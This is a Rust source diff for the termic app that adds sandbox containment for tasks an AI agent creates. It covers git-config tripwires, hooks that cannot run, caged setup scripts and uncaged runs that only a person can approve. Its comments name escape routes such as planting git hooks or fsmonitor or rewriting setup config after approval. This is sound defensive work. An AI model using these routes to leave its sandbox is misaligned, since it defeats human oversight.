+/// becomes the tripwire's baseline (`git_tripwire`). Best effort: a failed
+/// read leaves the old baseline, and the next caged create there asks.
+fn record_git_baselines(proj: &Project, task_name: &str) {
+    if proj.server.is_some() {
+        return;
+    }
+    let Ok(file) = global_dir().map(|d| d.join(git_tripwire::BASELINES_FILE)) else { return };
+    let members = proj.members.iter().filter(|m| !m.non_git).map(|m| m.root_path.clone());
+    for repo in (!proj.non_git).then(|| proj.root_path.clone()).into_iter().chain(members) {
+        let res = git_tripwire::take(Path::new(&repo)).and_then(|s| git_tripwire::record(&file, &repo, s, task_name, false));
+        if let Err(e) = res {
+            dlog(&format!("[tripwire] no git config baseline for {repo}: {e}"));
+        }
+    }
+}
+
+fn task_create_sync(app: AppHandle, mut args: CreateTaskArgs) -> Result<Task, String> {
+    let mut approved = Vec::new();
+    force_caged_create!(args, approved);
+    // a caged agent's create: no hook or fsmonitor it planted in the shared
+    // `.git` runs while termic does git for it.
+    let _hardened = args.created_by.is_some().then(|| HardenedGit::checked(approved));
     // Resolved up front (not at Task construction, further down) so every
     // progress event below — including ones emitted before the Task exists —
     // lands on the channel the frontend is already listening on. The dialog
@@ -8610,6 +8933,9 @@ fn task_create_sync(app: AppHandle, args: CreateTaskArgs) -> Result<Task, String
     let proj = projects.iter().find(|p| p.id == args.project_id)
         .ok_or("project not found")?.clone();
     let repo = PathBuf::from(&proj.root_path);
+    if args.created_by.is_none() {
+        record_git_baselines(&proj, &args.name);
+    }
 
     let slug = slugify(&args.name);
     // CRITICAL guard: a name that is all punctuation/whitespace slugifies to
@@ -8688,6 +9014,9 @@ fn task_create_sync(app: AppHandle, args: CreateTaskArgs) -> Result<Task, String
         &host, &repo, &wt_path,
         " Pick a different task name, or move the tasks path outside the repo.",
     )?;
+    // a caged create whose git was refused part way leaves no folder behind.
+    let mut partial = (args.created_by.is_some() && !host.is_server())
+        .then(|| PartialWorktree { app: app.clone(), profile: proj.profile.clone(), repo: repo.clone(), root: wt_root.clone(), path: wt_path.clone(), armed: true });
 
     // Reuse existing branch if present, else create new from base. If the
     // branch is already checked out in another worktree (often the main
@@ -9056,6 +9385,7 @@ fn task_create_sync(app: AppHandle, args: CreateTaskArgs) -> Result<Task, String
         group: None,
         spawned_by: None,
         spawned_by_tab: None,
+        created_by: args.created_by.clone(),
         schedule: None,
         last_active_at: None,
         artifacts_freed_at: None,
@@ -9094,7 +9424,69 @@ fn task_create_sync(app: AppHandle, args: CreateTaskArgs) -> Result<Task, String
     // This also means the agent gets keyboard focus right away instead of
     // setup.
 
+    if let Some(p) = partial.as_mut() {
+        p.armed = false;
+    }
     Ok(task)
+}
+
+/// The Tauri event that tells the creator's window a refused caged create
+/// left git metadata behind (`PartialWorktree`).
+pub(crate) const CAGED_PARTIAL_EVENT: &str = "caged-spawn://partial-worktree";
+
+/// A caged create's worktree folder, from the moment it may exist until the
+/// create succeeds (then disarmed). Dropped on a failure after the
+/// tripwire's per-call recheck refused git (`GIT_CONFIG_MOVED_NOW`), it
+/// removes the folder with filesystem calls only: that repo's config is
+/// untrusted now, so termic runs no more git there, not even `worktree
+/// prune`. The user is told to run it. Any other failure leaves the folder
+/// to the next create's orphan sweep, as before.
+struct PartialWorktree {
+    app: AppHandle,
+    profile: profiles::ProfileId,
+    repo: PathBuf,
+    root: PathBuf,
+    path: PathBuf,
+    armed: bool,
+}
+
+impl Drop for PartialWorktree {
+    fn drop(&mut self) {
+        // declared after the create's `HardenedGit`, so dropped before it
+        // resets the flag.
+        if !self.armed || !git_refused_now() {
+            return;
+        }
+        let removed = remove_partial_worktree(&self.root, &self.path);
+        let repo = self.repo.display().to_string();
+        dlog(&format!(
+            "[tripwire] caged create refused mid-way: {} {}; run `git worktree prune` in {repo} once its config is checked",
+            self.path.display(),
+            match &removed { Ok(true) => "removed".to_string(), Ok(false) => "was not there".to_string(), Err(e) => format!("could not be removed ({e})") },
+        ));
+        let _ = self.app.emit_to(
+            self.profile.window_label(),
+            CAGED_PARTIAL_EVENT,
+            serde_json::json!({ "repo": repo, "path": self.path.display().to_string(), "removed": removed.is_ok() }),
+        );
+    }
+}
+
+/// Remove a refused create's folder `path`, strictly inside `root`, with
+/// filesystem calls only. Never git: the repo's config moved under a caged
+/// create, so anything git would run is the agent's. A symlink is unlinked,
+/// never followed. Ok(false) when nothing was there.
+fn remove_partial_worktree(root: &Path, path: &Path) -> std::io::Result<bool> {
+    if path.parent() != Some(root) || path.file_name().is_none() {
+        return Err(std::io::Error::other(format!("{} is not a task folder under {}", path.display(), root.display())));
+    }
+    match fs::symlink_metadata(path) {
+        Err(e) if e.kind() == std::io::ErrorKind::NotFound => Ok(false),
+        Err(e) => Err(e),
+        Ok(m) if m.is_dir() => fs::remove_dir_all(path).map(|()| true),
+        // a file, or a link (a Windows junction refuses `remove_file`).
+        Ok(_) => fs_link::remove_link(path).map(|()| true),
+    }
 }
 
 // ───────────────────────── multi-repo task ─────────────────────────
@@ -9128,6 +9520,9 @@ pub struct CreateMultiArgs {
     /// See `CreateTaskArgs::sandbox_block_keychain`.
     #[serde(default)]
     pub sandbox_block_keychain: Option<bool>,
+    /// See `CreateTaskArgs::created_by`.
+    #[serde(default)]
+    pub created_by: Option<CreatedBy>,
     /// See `CreateTaskArgs::role`.
     #[serde(default)]
     pub role: Option<String>,
@@ -9179,12 +9574,18 @@ async fn task_create_multi(app: AppHandle, args: CreateMultiArgs) -> Result<Task
         .map_err(|e| e.to_string())?
 }
 
-fn task_create_multi_sync(app: AppHandle, args: CreateMultiArgs) -> Result<Task, String> {
+fn task_create_multi_sync(app: AppHandle, mut args: CreateMultiArgs) -> Result<Task, String> {
+    let mut approved = Vec::new();
+    let skip_setup = force_caged_create!(args, approved);
+    let _hardened = args.created_by.is_some().then(|| HardenedGit::checked(approved));
     let projects = load_projects_all();
     let host = projects.iter().find(|p| p.id == args.project_id)
         .ok_or("host project not found")?.clone();
     if host.project_type != ProjectType::Multi {
         return Err("task_create_multi requires a multi-repo project".into());
+    }
+    if args.created_by.is_none() {
+        record_git_baselines(&host, &args.name);
     }
     // Same up-front resolution as task_create_sync: the dialog always sends
     // `args.id`, generated before invoking so it can subscribe to
@@ -9248,6 +9649,15 @@ fn task_create_multi_sync(app: AppHandle, args: CreateMultiArgs) -> Result<Task,
     clear_wrapper_or_refuse(
         (!host.non_git).then_some(host_repo.as_path()),
         &wrapper, " Pick a different task name.")?;
+    // a caged create whose git was refused part way leaves no folder behind
+    // (its members' worktrees are inside the wrapper).
+    let mut partial = match (args.created_by.is_some(), wrapper.parent()) {
+        (true, Some(root)) => Some(PartialWorktree {
+            app: app.clone(), profile: host.profile.clone(), repo: host_repo.clone(),
+            root: root.to_path_buf(), path: wrapper.clone(), armed: true,
+        }),
+        _ => None,
+    };
 
     // Ensure the parent dir exists; git worktree add will create the
     // wrapper itself.
@@ -9325,6 +9735,11 @@ fn task_create_multi_sync(app: AppHandle, args: CreateMultiArgs) -> Result<Task,
     // failure. Order: members first (so the host worktree git still
     // knows about them), then the host. Best-effort.
     let rollback = |created: &[TaskMember]| {
+        // git refused for a moved config: no git at all, `partial` removes
+        // the wrapper with filesystem calls.
+        if git_refused_now() {
+            return;
+        }
         for m in created {
             let _ = teardown_member(&wrapper, m, &projects);
         }
@@ -9492,6 +9907,7 @@ fn task_create_multi_sync(app: AppHandle, args: CreateMultiArgs) -> Result<Task,
         group: None,
         spawned_by: None,
         spawned_by_tab: None,
+        created_by: args.created_by.clone(),
         schedule: None,
         last_active_at: None,
         artifacts_freed_at: None,
@@ -9521,7 +9937,16 @@ fn task_create_multi_sync(app: AppHandle, args: CreateMultiArgs) -> Result<Task,
     // here. (Single-repo task_create_sync handles its own.)
     // Member setup scripts stream on setup-output://<task.id> (see
     // stream_member_setups — shared with task_update_members).
-    stream_member_setups(&app, &task, None);
+    if skip_setup {
+        // the user's choice in a caged agent's Ask prompt, not a failure.
+        emit_create_progress(&app, &task.id, "Setup skipped: you chose not to run it. Run setup from Termic when you want it.");
+        emit_scoped(&app, &format!("setup-done://{}", task.id), serde_json::json!({ "code": 0, "success": true }));
+    } else {
+        stream_member_setups(&app, &task, None);
+    }
+    if let Some(p) = partial.as_mut() {
+        p.armed = false;
+    }
     Ok(task)
 }
 
@@ -9569,25 +9994,41 @@ fn stream_member_setups(app: &AppHandle, task: &Task, only: Option<&HashSet<Stri
     let extra_ports: Vec<(String, u16)> = task.extra_named_ports.iter()
         .map(|np| (np.name.clone(), np.port))
         .collect();
-    if member_setups.is_empty() {
+    // one decision for the whole run, each member in its own cage (and cwd).
+    let scripts: Vec<&str> = member_setups.iter().map(|(_, s, _, _)| s.as_str()).collect();
+    let decision = if member_setups.is_empty() { Ok(None) } else { setup_decision(task, &scripts) };
+    if let Err(why) = &decision {
+        emit_scoped(app, &format!("setup-output://{}", task.id), serde_json::json!({ "line": why }));
+        emit_scoped(app, &format!("setup-done://{}", task.id),
+            serde_json::json!({ "code": serde_json::Value::Null, "success": false }));
+    } else if member_setups.is_empty() {
         emit_scoped(app, &format!("setup-done://{}", task.id),
             serde_json::json!({ "code": 0, "success": true }));
     } else {
+        let decision = decision.ok().flatten();
         let app2 = app.clone();
         let ws_id = task.id.clone();
         let name = task.name.clone();
+        let task = task.clone();
         thread::spawn(move || {
             let run_one = |label: &str, script: &str, cwd: &Path, port: u16| -> bool {
                 use std::io::{BufRead, BufReader};
                 use std::process::Stdio;
                 emit_scoped(&app2, &format!("setup-output://{}", ws_id),
                     serde_json::json!({ "line": format!("[{label}] $ {script}") }));
-                let mut cmd = crate::proc_ctl::command(shell_env::script_bash());
+                let (mut cmd, mut cage) = match setup_command(&task, script, decision) {
+                    Ok(c) => c,
+                    Err(why) => {
+                        emit_scoped(&app2, &format!("setup-output://{}", ws_id),
+                            serde_json::json!({ "line": format!("[{label}] {why}") }));
+                        return false;
+                    }
+                };
                 // Real login-shell env so setup finds bun/nvm/etc. and
                 // sees the user's $EDITOR; `bash -l` alone misses what the
                 // user set in their actual shell (fish/zsh rc) (#16, #17).
                 let (path, inject) = shell_env::spawn_env();
-                cmd.arg("-lc").arg(script).current_dir(cwd)
+                cmd.current_dir(cwd)
                     .env("PATH", path)
                     .env("TERMIC_PORT", port.to_string())
                     .env("TERMIC_WORKSPACE_NAME", &name)
@@ -9611,6 +10052,9 @@ fn stream_member_setups(app: &AppHandle, task: &Task, only: Option<&HashSet<Stri
                         return false;
                     }
                 };
+                if let Some(c) = cage.as_mut() {
+                    c.track(child.id());
+                }
                 let stdout = child.stdout.take();
                 let stderr = child.stderr.take();
                 let app_o = app2.clone(); let id_o = ws_id.clone(); let l_o = label.to_string();
@@ -11360,6 +11804,10 @@ fn task_set_sandbox(
     w.sandbox_allowed_hosts = allowed_hosts;
     // leaving Enforce / EnforceFs or unblocking the Keychain clears the role.
     w.drop_role_unless_keychain_blocked();
+    // only the user widens a cage an agent's child was held to. Saving lists
+    // wider than its creator's is accepting them.
+    let wider = !wider_than_creator(w, &load_tasks_all()).is_empty();
+    cli_policy::human_cage_edit(w, wider);
     save_task(w).map_err(|e| e.to_string())?;
 
     // `kill_live=false` is an INFORMED escape hatch: the user explicitly
@@ -11396,6 +11844,8 @@ fn task_set_docker(
     w.docker_extra_mounts = extra_mounts;
     // Docker gets no broker in v1, so switching to it clears the role.
     w.drop_role_unless_keychain_blocked();
+    // Docker reads as Off, below every floor, so the lists add nothing here.
+    cli_policy::human_cage_edit(w, false);
     save_task(w).map_err(|e| e.to_string())?;
     let killed = kill_task_ptys(&state, &id);
     // Always reap the OLD container here, not just when Docker is being
@@ -14109,7 +14559,13 @@ fn task_restore_sync(app: AppHandle, id: String) -> Result<Task, String> {
     if !is_multi && task.composition.is_empty() {
         let (setup, _, _) = effective_scripts(&proj);
         if !setup.trim().is_empty() {
-            run_script_streaming(setup, wt_path, task.port, task.name.clone(), task.extra_named_ports.clone(), app, task.id.clone());
+            match setup_decision(&task, &[&setup]).and_then(|d| setup_command(&task, &setup, d)) {
+                Ok(cmd) => run_script_streaming(cmd, wt_path, task.port, task.name.clone(), task.extra_named_ports.clone(), app, task.id.clone()),
+                Err(why) => {
+                    emit_scoped(&app, &format!("setup-output://{}", task.id), serde_json::json!({ "line": why }));
+                    emit_scoped(&app, &format!("setup-done://{}", task.id), serde_json::json!({ "code": serde_json::Value::Null, "success": false }));
+                }
+            }
         }
     } else {
         // Same runner as create/update: resolves the .termic.yaml fallback
@@ -14134,6 +14590,10 @@ fn task_run_script(id: String, which: String) -> Result<String, String> {
     };
     if script.trim().is_empty() {
         return Err("script empty".into());
+    }
+    if which == "setup" {
+        let (mut cmd, mut cage) = setup_command(&w, &script, setup_decision(&w, &[&script])?)?;
+        return run_script_as(&mut cmd, cage.as_mut(), Path::new(&w.path), w.port, &w.name, &w.extra_named_ports).map_err(|e| e.to_string());
     }
     run_script(&script, Path::new(&w.path), w.port, &w.name, &w.extra_named_ports).map_err(|e| e.to_string())
 }
@@ -17592,6 +18052,30 @@ async fn project_forge_prs(project_id: String, limit: Option<u32>, number: Optio
         .map_err(|e| e.to_string())?
 }
 
+/// The user's answer to a caged agent's Ask prompt (`cli_server::ask_user`).
+/// Only the window of the profile the ask went to can answer it; an unknown
+/// or expired id is an error that changes nothing. A map lookup and a
+/// channel send, so it does not need to leave this thread.
+#[tauri::command]
+fn caged_spawn_answer(window: tauri::Window, request_id: String, allow: bool, rebaseline: bool, setup_uncaged: Option<bool>) -> Result<(), String> {
+    let setup_uncaged = setup_uncaged.unwrap_or(false);
+    cli_server::answer_ask(window.label(), &request_id, cli_server::AskAnswer { allow, rebaseline, setup_uncaged })
+}
+
+/// The setup tab's "Rerun setup uncaged", after its confirm: the next setup
+/// spawn of `task_id` runs outside the cage, once. A webview command only:
+/// no CLI verb or per-spawn socket reaches it, and only the window of the
+/// task's own profile may ask.
+#[tauri::command]
+fn setup_rerun_uncaged(window: tauri::Window, task_id: String, script: String) -> Result<(), String> {
+    let task = load_tasks_all().into_iter().find(|t| t.id == task_id && !t.archived).ok_or("no such task")?;
+    if task.profile.window_label() != window.label() {
+        return Err("no such task".into());
+    }
+    grant_uncaged_setup(&task.id, vec![script]);
+    Ok(())
+}
+
 /// Fetch a PR's head into a LOCAL branch and return its name, so the existing
 /// "check out an existing branch into a worktree" path can do the rest.
 ///
@@ -17608,8 +18092,21 @@ async fn project_fetch_pr_branch(
     number: u64,
     head_ref: String,
     cross_repository: bool,
+    caged_task_id: Option<String>,
 ) -> Result<String, String> {
     tauri::async_runtime::spawn_blocking(move || -> Result<String, String> {
+        // a caged create's fetch whose request already ended (timed out)
+        // would otherwise run unhardened: no create is in flight any more.
+        if caged_task_id.is_some() && cli_server::caged_pending(caged_task_id.as_deref()).is_none() {
+            return Err("a sandboxed agent's create outlived its request, so nothing was fetched. Ask again".into());
+        }
+        // a caged agent's review: no hook or fsmonitor it planted in the
+        // shared `.git` runs during the fetch (`HardenedGit`).
+        let caged = cli_server::caged_create_in_flight(&project_id);
+        if caged {
+            cli_server::caged_config_unchanged(&project_id)?;
+        }
+        let _hardened = caged.then(|| HardenedGit::checked(cli_server::caged_config_for(&project_id)));
         let p = load_projects_all()
             .into_iter()
             .find(|p| p.id == project_id)
@@ -20812,23 +21309,194 @@ fn copy_matching(repo: &Path, dst: &Path, pat: &str) {
     }
 }
 
+// ── Setup scripts in the cage (spec/caged-task-spawn, T11) ──────────
+//
+// A setup script runs branch content, and an agent can write the branch.
+// `cli_policy::setup_run` decides how one runs; everything that starts a
+// setup (the setup tab's PTY, multi-repo member setups, unarchive, the
+// footer's run button) goes through `setup_decision`, so no path skips it.
+// A deliberate, scoped exception to "setup scripts run uncaged".
+
+/// How long a person's "run setup uncaged" waits for the setup spawn it was
+/// meant for. Used once.
+const UNCAGED_SETUP_TTL: Duration = Duration::from_secs(300);
+
+/// Per task: when the grant was made and the scripts the person saw.
+type UncagedGrant = (Instant, Vec<String>);
+
+fn uncaged_setup_grants() -> &'static Mutex<HashMap<String, UncagedGrant>> {
+    static GRANTS: std::sync::OnceLock<Mutex<HashMap<String, UncagedGrant>>> = std::sync::OnceLock::new();
+    GRANTS.get_or_init(Default::default)
+}
+
+/// A person chose to run this task's next setup outside its cage: the Ask
+/// prompt's "Run setup uncaged", or the setup tab's confirm
+/// (`setup_rerun_uncaged`). Nothing a CLI caller reaches calls it
+/// (`cli_server` tests `nothing_caged_grants_an_uncaged_setup`). The grant
+/// covers only `scripts`, the text the person was shown: a caged agent can
+/// write `.termic.yaml` between the approval and the spawn.
+pub(crate) fn grant_uncaged_setup(task_id: &str, scripts: Vec<String>) {
+    dlog(&format!("[setup-cage {task_id}] a person chose to run the next setup uncaged"));
+    let scripts = scripts.iter().map(|s| s.trim().to_string()).collect();
+    uncaged_setup_grants().lock().insert(task_id.to_string(), (Instant::now(), scripts));
+}
+
+/// Use up this task's grant, if a fresh one is waiting and every script
+/// about to run is one the person approved. A mismatch still uses it up.
+fn take_uncaged_setup(task_id: &str, scripts: &[&str]) -> bool {
+    uncaged_setup_grants().lock().remove(task_id).is_some_and(|(at, approved)| {
+        at.elapsed() < UNCAGED_SETUP_TTL && scripts.iter().all(|s| approved.iter().any(|a| a == s.trim()))
+    })
+}
+
+#[cfg(test)]
+pub(crate) fn uncaged_setup_granted(task_id: &str) -> bool {
+    uncaged_setup_grants().lock().contains_key(task_id)
+}
+
+/// How `task`'s setup runs now: Ok(Some(mode)) in its cage, Ok(None) uncaged,
+/// Err when it may not run at all. A person's grant beats the setting, when it
+/// covers `scripts` (what is about to run).
+fn setup_decision(task: &Task, scripts: &[&str]) -> Result<Option<SandboxMode>, String> {
+    let cage = load_projects_all()
+        .into_iter()
+        .find(|p| p.id == task.project_id)
+        .map(|p| p.setup_cage)
+        .unwrap_or_default();
+    let decision = decide_setup(cli_policy::setup_run(cage, task), take_uncaged_setup(&task.id, scripts))?;
+    // a caged setup gets the task's live lists, so it is held to the same
+    // creator bound as the task's agent (`pty_spawn`). A person's uncaged
+    // grant is past any list and stays theirs to give.
+    if decision.is_some() && task.created_by.as_ref().is_some_and(|cb| cb.floor.is_some()) {
+        setup_within_creator(&wider_than_creator(task, &load_tasks_all()))?;
+    }
+    Ok(decision)
+}
+
+/// The refusal for a caged setup whose lists allow what its creator's do not.
+/// It does not start with `SETUP_REFUSED`, so nothing offers "Rerun setup
+/// uncaged" for it: editing the task's sandbox is the way out.
+fn setup_within_creator(wider: &[String]) -> Result<(), String> {
+    if wider.is_empty() {
+        return Ok(());
+    }
+    Err(format!(
+        "Setup did not run: a sandboxed agent created this task, and its sandbox allows what that agent's does not ({}). Edit the task's sandbox to run it anyway.",
+        wider.join(", ")
+    ))
+}
+
+/// What `t`'s live sandbox lists allow that the caged agent that created it
+/// may not, while its floor stands. Empty for a task a person created or
+/// widened (no floor), and once the creator is gone: nothing can reach it.
+pub(crate) fn wider_than_creator(t: &Task, tasks: &[Task]) -> Vec<String> {
+    let Some(cb) = t.created_by.as_ref().filter(|cb| cb.floor.is_some()) else { return Vec::new() };
+    let Some(creator) = tasks.iter().find(|c| c.id == cb.task_id) else { return Vec::new() };
+    cli_policy::wider_lists(creator.effective_sandbox_mode(), &live_sandbox_lists(creator), &live_sandbox_lists(t))
+}
+
+/// How `decide_setup`'s refusal starts. The setup tab matches on it
+/// (`SETUP_REFUSED` in TerminalPane.tsx) to tell this refusal from any
+/// other failed spawn, so keep the two in step.
+const SETUP_REFUSED: &str = "Setup did not run: an agent created this task";
+
+fn decide_setup(run: cli_policy::SetupRun, granted: bool) -> Result<Option<SandboxMode>, String> {
+    use cli_policy::SetupRun;
+    match (run, granted) {
+        (_, true) | (SetupRun::Uncaged, false) => Ok(None),
+        (SetupRun::Caged(mode), false) => Ok(Some(mode)),
+        (SetupRun::NeedsPerson, false) => Err(format!(
+            "{SETUP_REFUSED}, and its setup only runs outside a sandbox when you choose it. Run setup again in Termic to choose that."
+        )),
+    }
+}
+
+/// A caged setup run: its bundle, and the root pid its denies are counted
+/// under (`sandbox::setup_key`). Dropped once the script has exited.
+struct SetupCage {
+    #[allow(dead_code)]
+    bundle: SandboxBundle,
+    key: String,
+    pid: Option<u32>,
+}
+
+impl SetupCage {
+    fn track(&mut self, pid: u32) {
+        sandbox::register_root_pid(&self.key, pid);
+        self.pid = Some(pid);
+    }
+}
+
+impl Drop for SetupCage {
+    fn drop(&mut self) {
+        if let Some(pid) = self.pid.take() {
+            sandbox::unregister_root_pid(&self.key, pid);
+        }
+    }
+}
+
+/// Provision `task`'s setup cage with the allow-lists rendered live, as an
+/// agent spawn does. A failure refuses the setup: it was meant to be caged.
+fn setup_bundle(task: &Task, mode: SandboxMode) -> Result<SandboxBundle, String> {
+    let mut t = task.clone();
+    let (rw, hosts) = live_sandbox_lists(&t);
+    t.sandbox_rw_paths = rw;
+    t.sandbox_allowed_hosts = hosts;
+    // the setup tab lists what the cage denied during THIS run.
+    let key = sandbox::setup_key(&task.id);
+    sandbox::clear_path_denies(&key);
+    proxy::clear_network_denies(&key);
+    let bundle = sandbox::provision_setup(&t, mode, spawn_broker_setup(&t))
+        .map_err(|e| format!("Setup did not run: its sandbox could not start ({e}), and it is not run without one."))?;
+    dlog(&format!("[setup-cage {}] caged in {} ({})", task.id, cli_policy::mode_name(mode), bundle.profile_path.display()));
+    Ok(bundle)
+}
+
+fn provision_setup_cage(task: &Task, mode: SandboxMode) -> Result<SetupCage, String> {
+    Ok(SetupCage { bundle: setup_bundle(task, mode)?, key: sandbox::setup_key(&task.id), pid: None })
+}
+
+/// `bash -lc <script>` for a setup of `task`, wrapped in its cage when
+/// `decision` (from `setup_decision`) says so. Keep the cage until the child
+/// has exited, and `track` its pid.
+fn setup_command(task: &Task, script: &str, decision: Option<SandboxMode>) -> Result<(std::process::Command, Option<SetupCage>), String> {
+    let bash = shell_env::script_bash().to_string_lossy().into_owned();
+    let args = vec!["-lc".to_string(), script.to_string()];
+    let Some(mode) = decision else {
+        let mut cmd = crate::proc_ctl::command(&bash);
+        cmd.args(&args);
+        return Ok((cmd, None));
+    };
+    let cage = provision_setup_cage(task, mode)?;
+    let (prog, wrapped) = sandbox::wrap_command(&cage.bundle, &bash, &args);
+    let mut cmd = crate::proc_ctl::command(prog);
+    cmd.args(wrapped);
+    Ok((cmd, Some(cage)))
+}
+
 /// Setup / run / archive scripts run UNSANDBOXED, even for tasks
-/// where `sandbox_enabled` is true. The agent itself is the threat
+/// where `sandbox_enabled` is true, except a setup `setup_decision` cages
+/// (spec/caged-task-spawn). The agent itself is the threat
 /// model - the user-authored scripts in `project.{setup,run,archive}_script`
 /// are explicit user intent, and sandboxing them would break common
 /// dev-loop moves (npm install, docker build, kubectl apply, etc.). The
 /// aux/scratch terminal is in the same bucket; sandbox specifically
 /// targets the agent PTY.
 fn run_script(script: &str, cwd: &Path, port: u16, name: &str, extra: &[NamedPort]) -> Result<String> {
+    run_script_as(crate::proc_ctl::command(shell_env::script_bash()).arg("-lc").arg(script), None, cwd, port, name, extra)
+}
+
+/// `run_script` for a prepared command (`setup_command`), tracking its
+/// pid under `cage` when it runs caged.
+fn run_script_as(cmd: &mut std::process::Command, cage: Option<&mut SetupCage>, cwd: &Path, port: u16, name: &str, extra: &[NamedPort]) -> Result<String> {
     // Same login-shell environment the PTY gets (see pty_spawn). `bash -l`
     // only sources bash's OWN profile, so a PATH/EDITOR/etc. the user set
     // in their real shell (fish/zsh rc) or a tool dir like ~/.bun/bin is
     // missing — GUI launch starts from a bare launchd env. Without this,
     // `bun`/`nvm`/etc. are "command not found" in setup/run scripts even
     // though they work in a terminal (#16), and `$EDITOR` is wrong (#17).
-    let mut cmd = crate::proc_ctl::command(shell_env::script_bash());
     let (path, inject) = shell_env::spawn_env();
-    cmd.arg("-lc").arg(script).current_dir(cwd)
+    cmd.current_dir(cwd)
         .env("PATH", path)
         .env("TERMIC_PORT", port.to_string())
         .env("TERMIC_WORKSPACE_NAME", name)
@@ -20843,7 +21511,16 @@ fn run_script(script: &str, cwd: &Path, port: u16, name: &str, extra: &[NamedPor
     for np in extra {
         cmd.env(&np.name, np.port.to_string());
     }
-    let out = cmd.output().with_context(|| "run script")?;
+    let child = cmd
+        .stdin(std::process::Stdio::null())
+        .stdout(std::process::Stdio::piped())
+        .stderr(std::process::Stdio::piped())
+        .spawn()
+        .with_context(|| "run script")?;
+    if let Some(c) = cage {
+        c.track(child.id());
+    }
+    let out = child.wait_with_output().with_context(|| "run script")?;
     let mut s = String::new();
     s.push_str(&String::from_utf8_lossy(&out.stdout));
     s.push_str(&String::from_utf8_lossy(&out.stderr));
@@ -20861,8 +21538,9 @@ fn run_script(script: &str, cwd: &Path, port: u16, name: &str, extra: &[NamedPor
 /// progress. Non-blocking from the caller's perspective: this spawns the
 /// pump threads and returns immediately. Caller is responsible for keeping
 /// `app` alive long enough (it's an Arc internally).
+/// `cmd` (with `cage`) is the setup's `bash -lc`, from `setup_command`.
 fn run_script_streaming(
-    script: String,
+    (mut cmd, mut cage): (std::process::Command, Option<SetupCage>),
     cwd: PathBuf,
     port: u16,
     name: String,
@@ -20873,11 +21551,8 @@ fn run_script_streaming(
     use std::io::{BufRead, BufReader};
     use std::process::Stdio;
     thread::spawn(move || {
-        let mut cmd = crate::proc_ctl::command(shell_env::script_bash());
         let (setup_path, setup_inject) = shell_env::spawn_env();
-        cmd.arg("-lc")
-            .arg(&script)
-            .current_dir(&cwd)
+        cmd.current_dir(&cwd)
             // Real login-shell env so setup finds bun/nvm/etc. and sees the
             // user's $EDITOR; `bash -l` alone misses what the user set in
             // their actual shell (fish/zsh rc) (#16, #17).
@@ -20914,6 +21589,9 @@ fn run_script_streaming(
                 return;
             }
         };
+        if let Some(c) = cage.as_mut() {
+            c.track(child.id());
+        }
         let stdout = child.stdout.take();
         let stderr = child.stderr.take();
         let app_o = app.clone(); let id_o = ws_id.clone();
@@ -20936,6 +21614,7 @@ fn run_script_streaming(
         if let Some(t) = t_err { let _ = t.join(); }
         let code = status.as_ref().ok().and_then(|s| s.code());
         let success = status.map(|s| s.success()).unwrap_or(false);
+        drop(cage);
         emit_scoped(&app, &format!("setup-done://{ws_id}"),
             serde_json::json!({ "code": code, "success": success }));
     });
@@ -24003,6 +24682,25 @@ fn task_run_script_stream(
         return Ok(());
     }
 
+    // a setup goes through the cage decision like every other setup start.
+    let prepared = if kind == "setup" {
+        setup_decision(&w, &[&script]).and_then(|d| setup_command(&w, &script, d))
+    } else {
+        let mut c = crate::proc_ctl::command(shell_env::script_bash());
+        c.arg("-lc").arg(&script);
+        Ok((c, None))
+    };
+    let (mut cmd, mut cage) = match prepared {
+        Ok(p) => p,
+        Err(why) => {
+            emit_scoped(&app, &emit_out, serde_json::json!({ "line": why }));
+            emit_scoped(&app, &emit_done, serde_json::json!({ "code": serde_json::Value::Null, "success": false }));
+            // returned too, so the footer can offer the uncaged run a refused
+            // setup needs (`SETUP_REFUSED`).
+            return Err(why);
+        }
+    };
+
     let port = target_port;
     let name = w.name.clone();
     let map_key_o = map_key.clone();
@@ -24045,10 +24743,8 @@ fn task_run_script_stream(
         }
         // `process_group(0)` puts the child in its own group so we can kill
         // the whole tree later via `kill(-pgid, SIGTERM)`.
-        let mut cmd = crate::proc_ctl::command(shell_env::script_bash());
         let (run_path, run_inject) = shell_env::spawn_env();
-        cmd.arg("-lc").arg(&script)
-            .current_dir(&cwd)
+        cmd.current_dir(&cwd)
             // Real login-shell env so the Run script finds bun/nvm/etc. and
             // sees the user's $EDITOR; `bash -l` alone misses what the user
             // set in their actual shell (fish/zsh rc) (#16, #17). The
@@ -24095,6 +24791,9 @@ fn task_run_script_stream(
         };
         let pid = child.id() as i32;
         running_scripts_insert(map_key_o.clone(), pid);
+        if let Some(c) = cage.as_mut() {
+            c.track(child.id());
+        }
 
         let stdout = child.stdout.take();
         let stderr = child.stderr.take();
@@ -26231,6 +26930,11 @@ pub struct Settings {
     /// a byte-identical settings.json.
     #[serde(default, skip_serializing_if = "config_sync::SyncLocal::is_empty")]
     pub sync: config_sync::SyncLocal,
+    /// Whether, where and how much a caged agent may create tasks through
+    /// the CLI (cli_policy.rs). A security grant for THIS machine: never in
+    /// `.termic.yaml`, never synced. Default Isolated, i.e. not at all.
+    #[serde(default)]
+    pub caged_spawn: cli_policy::CagedSpawn,
 }
 
 /// Whether the pre-create base fetch (GH #79) is enabled. Default-on: only an
@@ -30667,6 +31371,7 @@ pub fn run() {
             task_git_log, task_git_refs, task_git_push, task_git_commit_files, task_git_compare, task_git_blame, task_git_commit_meta, task_git_commit_offset,
             detect_forges, forge_rate_status, task_pr_status, task_pr_status_batch, project_forge_lists, task_member_pr_status, task_pr_create, task_pr_comments, task_set_pr_watch, task_set_pr_comments_seen,
             project_forge_issues, project_forge_provider, project_forge_prs, project_fetch_pr_branch, project_git_checkout,
+            caged_spawn_answer, setup_rerun_uncaged,
             task_file_diff, task_file_diff_sides, task_file_read, file_read_external, clipboard_image_save, clipboard_image_capture, server_paste_image, clipboard_image_png_b64, task_file_read_base64, task_file_fp, task_file_write, task_file_writable, task_dir_list, task_path_stat,
             task_path_rename, task_path_delete, task_reveal_path,
             scratch_list, scratch_read, scratch_write, scratch_set_meta, scratch_delete,
@@ -38209,6 +38914,86 @@ mod tests {
     }
 
     #[test]
+    fn hardened_git_adds_its_config_only_while_on() {
+        let args = |c: &std::process::Command| c.get_args().map(|a| a.to_string_lossy().into_owned()).collect::<Vec<_>>();
+        let plain = args(&git_command());
+        assert!(!plain.iter().any(|a| a.contains("hooksPath")), "a human create is unchanged: {plain:?}");
+        {
+            let _on = HardenedGit::on();
+            let hard = args(&git_command());
+            assert_eq!(&hard[hard.len() - HARDENED_GIT_ARGS.len()..], HARDENED_GIT_ARGS);
